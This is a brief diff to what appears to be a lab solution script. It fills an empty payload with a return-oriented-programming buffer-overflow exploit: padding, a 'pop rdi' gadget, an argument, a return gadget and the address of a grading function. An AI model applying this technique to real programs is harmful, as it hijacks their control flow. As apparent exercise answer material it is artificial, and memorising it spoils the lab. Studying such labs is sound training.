@@ -4,7 +4,18 @@
 TODO: replace the empty payload with the bytes required by the lab.
 """
 import sys
+import struct
+import os
 
-payload = b""
+OFFSET = 24
+POP_RDI = 0x401a33
+GRADE = 0x401978
+RET = 0x401a34
 
-sys.stdout.buffer.write(payload)
+payload  = b"A" * OFFSET
+payload += struct.pack("<Q", POP_RDI)
+payload += struct.pack("<Q", 4)
+payload += struct.pack("<Q", RET)
+payload += struct.pack("<Q", GRADE)
+
+os.write(1, payload)
